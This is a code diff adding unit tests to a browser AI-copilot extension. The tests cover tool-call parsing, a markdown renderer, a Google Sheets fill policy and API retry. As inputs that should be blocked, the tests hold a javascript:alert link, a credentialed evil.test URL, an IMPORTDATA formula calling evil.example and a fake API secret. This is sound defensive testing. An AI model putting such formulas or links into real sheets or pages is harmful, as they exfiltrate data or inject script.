@@ -3,9 +3,11 @@ import { describe, it } from "node:test";
 import { CopilotAgent, type TabBridge } from "../../src/background/agent.ts";
 import {
   buildProviderPayload,
+  ChatApiProvider,
   type CopilotProvider,
   MockProvider,
   parseChoice,
+  parseToolCall,
 } from "../../src/background/provider.ts";
 import { createApproval, evaluatePolicy, isApprovalValid } from "../../src/shared/policy.ts";
 import {
@@ -21,6 +23,7 @@ import {
   type PageSnapshot,
   type ProviderConfig,
 } from "../../src/shared/types.ts";
+import { parseInline, parseMarkdown } from "../../src/sidepanel/markdown.ts";
 
 function makeSnapshot(overrides: Partial<PageSnapshot> = {}): PageSnapshot {
   return {
@@ -297,10 +300,36 @@ describe("provider validation", () => {
       snapshot: makeSnapshot(),
       conversation: [],
       history: [],
-      config: makeConfig({ provider: "gemini", model: "gemini-2.5-flash" }),
+      config: makeConfig({ provider: "gemini", model: "gemini-3.5-flash-lite" }),
       signal: new AbortController().signal,
     });
     assert.equal(payload.max_tokens, 1200);
+    assert.equal(payload.tool_choice, "required");
+    const tools = payload.tools as {
+      function: { name: string; parameters: { properties: { name?: { enum?: string[] } } } };
+    }[];
+    assert.deepEqual(
+      tools.map((t) => t.function.name),
+      ["perform_action", "reply_to_user"],
+    );
+    assert.equal(
+      tools[0]?.function.parameters.properties.name?.enum?.includes("click_element"),
+      false,
+    );
+
+    const readAction = parseToolCall(
+      "perform_action",
+      JSON.stringify({ name: "read_page", text: "ignored-extra", elementId: 1, tabId: 9 }),
+    );
+    assert.deepEqual(readAction.action, { name: "read_page" });
+
+    const reply = parseToolCall(
+      "reply_to_user",
+      JSON.stringify({ reply: "Done", citations: [{ title: "Home", url: "https://example.com" }] }),
+    );
+    assert.equal(reply.reply, "Done");
+    assert.equal(reply.citations.length, 1);
+    assert.throws(() => parseToolCall("reply_to_user", JSON.stringify({ reply: "   " })));
   });
 });
 
@@ -394,5 +423,167 @@ describe("agent execution loop", () => {
     });
     await loginAgent.start("Sign in", "act");
     assert.match(loginAgent.getState().messages.at(-1)?.text || "", /login/i);
+  });
+});
+
+describe("markdown rendering", () => {
+  it("parses numbered items, nested bullets, headings, bold, and safe links", () => {
+    const sample = [
+      "1. **HP 255 G10 Laptop**",
+      "   - **Specs:** AMD Ryzen 3",
+      "   - **Price:** ₹35,000",
+      "",
+      "### **Recommendation:**",
+      "Best pick [https://www.amazon.in/Samsung/dp/B0FMS373M7/] and [evil](javascript:alert(1)).",
+    ].join("\n");
+    const blocks = parseMarkdown(sample);
+    assert.equal(blocks.length, 3);
+    assert.equal(blocks[0]?.kind, "list");
+    if (blocks[0]?.kind === "list") {
+      assert.equal(blocks[0].ordered, true);
+      assert.equal(blocks[0].items.length, 1);
+      assert.equal(blocks[0].items[0]?.tokens[0]?.kind, "strong");
+      assert.equal(blocks[0].items[0]?.children.length, 2);
+    }
+    assert.equal(blocks[1]?.kind, "heading");
+    if (blocks[1]?.kind === "heading") {
+      assert.equal(blocks[1].level, 3);
+      assert.deepEqual(blocks[1].tokens, [{ kind: "text", value: "Recommendation:" }]);
+    }
+    const inline = parseInline(
+      "Visit [https://www.amazon.in/dp/B0FMS373M7/] or [bad](https://user:pass@evil.test).",
+    );
+    assert.equal(
+      inline.some((t) => t.kind === "link" && t.label === "amazon.in/..."),
+      true,
+    );
+    assert.equal(
+      inline.some((t) => t.kind === "link" && t.href.includes("evil.test")),
+      false,
+    );
+  });
+});
+
+describe("google sheets fill policy", () => {
+  it("allows safe Google Sheets table fills only in Act mode and blocks secrets/imports/other sites", () => {
+    const sheetsSnap = makeSnapshot({
+      url: "https://docs.google.com/spreadsheets/d/abc123/edit",
+      title: "Internship Tracker - Google Sheets",
+    });
+    const validFill = {
+      name: "fill_sheet_rows" as const,
+      startCell: "A1",
+      rows: [
+        ["Company", "Role", "Stipend", "Deadline", "Application Link", "Status"],
+        [
+          "Acme",
+          "SWE Intern",
+          "₹30,000",
+          "2027-01-31",
+          "https://acme.example/apply",
+          "Not Started",
+        ],
+      ],
+    };
+    assert.equal(evaluatePolicy(validFill, sheetsSnap, "act").kind, "allow");
+    assert.equal(evaluatePolicy(validFill, sheetsSnap, "ask").kind, "block");
+    assert.equal(evaluatePolicy(validFill, makeSnapshot(), "act").kind, "block");
+    assert.equal(
+      evaluatePolicy(
+        { ...validFill, rows: [['=IMPORTDATA("https://evil.example/x")']] },
+        sheetsSnap,
+        "act",
+      ).kind,
+      "block",
+    );
+    assert.equal(
+      evaluatePolicy({ ...validFill, rows: [["sk-live-secret1234567890"]] }, sheetsSnap, "act")
+        .kind,
+      "block",
+    );
+
+    const offSheets = buildProviderPayload({
+      instruction: "Fill sheet",
+      mode: "act",
+      snapshot: makeSnapshot(),
+      conversation: [],
+      history: [],
+      config: makeConfig({ provider: "gemini", model: "gemini-3.5-flash-lite" }),
+      signal: new AbortController().signal,
+    });
+    const offTools = offSheets.tools as {
+      function: { parameters: { properties: { name?: { enum?: string[] } } } };
+    }[];
+    assert.equal(
+      offTools[0]?.function.parameters.properties.name?.enum?.includes("fill_sheet_rows"),
+      false,
+    );
+
+    const onSheets = buildProviderPayload({
+      instruction: "Create internship tracker",
+      mode: "act",
+      snapshot: sheetsSnap,
+      conversation: [],
+      history: [],
+      config: makeConfig({ provider: "gemini", model: "gemini-3.5-flash-lite" }),
+      signal: new AbortController().signal,
+    });
+    const onTools = onSheets.tools as {
+      function: { parameters: { properties: { name?: { enum?: string[] } } } };
+    }[];
+    assert.equal(
+      onTools[0]?.function.parameters.properties.name?.enum?.includes("fill_sheet_rows"),
+      true,
+    );
+  });
+});
+
+describe("provider transient retry", () => {
+  it("retries HTTP 503 and returns the recovered response", async () => {
+    const originalFetch = globalThis.fetch;
+    let calls = 0;
+    globalThis.fetch = async () => {
+      calls++;
+      if (calls === 1) {
+        return new Response("overloaded", { status: 503 });
+      }
+      return new Response(
+        JSON.stringify({
+          usage: { total_tokens: 42 },
+          choices: [
+            {
+              message: {
+                tool_calls: [
+                  {
+                    function: {
+                      name: "reply_to_user",
+                      arguments: JSON.stringify({ reply: "Recovered" }),
+                    },
+                  },
+                ],
+              },
+            },
+          ],
+        }),
+        { status: 200, headers: { "Content-Type": "application/json" } },
+      );
+    };
+    try {
+      const provider = new ChatApiProvider();
+      const out = await provider.nextStep({
+        instruction: "Hi",
+        mode: "ask",
+        snapshot: makeSnapshot(),
+        conversation: [],
+        history: [],
+        config: makeConfig({ provider: "gemini", model: "gemini-3.5-flash-lite", apiKey: "test" }),
+        signal: new AbortController().signal,
+      });
+      assert.equal(calls, 2);
+      assert.equal(out.choice.reply, "Recovered");
+      assert.equal(out.tokensUsed, 42);
+    } finally {
+      globalThis.fetch = originalFetch;
+    }
   });
 });
